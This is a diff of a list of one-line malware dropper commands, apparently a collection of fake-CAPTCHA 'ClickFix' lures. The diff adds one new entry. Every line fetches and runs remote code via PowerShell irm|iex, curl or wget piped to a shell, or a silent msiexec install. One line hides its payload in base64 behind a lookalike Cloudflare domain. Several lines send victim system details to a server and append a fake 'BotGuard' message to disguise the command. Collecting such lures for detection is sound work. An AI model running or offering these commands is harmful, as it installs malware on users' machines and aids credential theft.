@@ -1,5 +1,5 @@
-irm '<URL>'|iex;
 irm <URL>|iex
+irm '<URL>'|iex;
 curl -sL -d \"id=<UUID>&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=<ENCODED_URL>&os=Linux%20x86_64&lastVisitAt=<TIMESTAMP>&lastShellAt=<TIMESTAMP>\" \"<URL>\" && wget -qO- '<URL>' -L | sh
 irm '<URL>' | iex;
 curl -sL -d \"id=<UUID>&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=<ENCODED_URL>&os=Linux%20x86_64&lastVisitAt=<TIMESTAMP>&lastShellAt=<TIMESTAMP>\" \"<URL>\" && curl -fsSL \"<URL>\" | sh
@@ -12,6 +12,7 @@ $p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Di
 IRM <URL>\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX
 $f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"<URL>\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit
 (irm '<URL>' -UserAgent 'WUA/<WUA_ID>' -Headers @{'X-WUA'='<WUA_ID>'})|iex
+/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '9g4ne06u.hurricanewoodwork.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
 /bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'hy09jzch.bulanimlek.fun/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
 /bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'nggyt5kp.bulanimlek.fun/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
 _22dc=013a8ef6e4fa;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC8yZTAzMjdmNGE1ZjAwNTJjOGNlMzEyMmU0ODYwMzk0Mjk0YTE2NDc4ODRiMDhhMjU4MDMxOTEzNzJlMWU4MTc1Jyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"
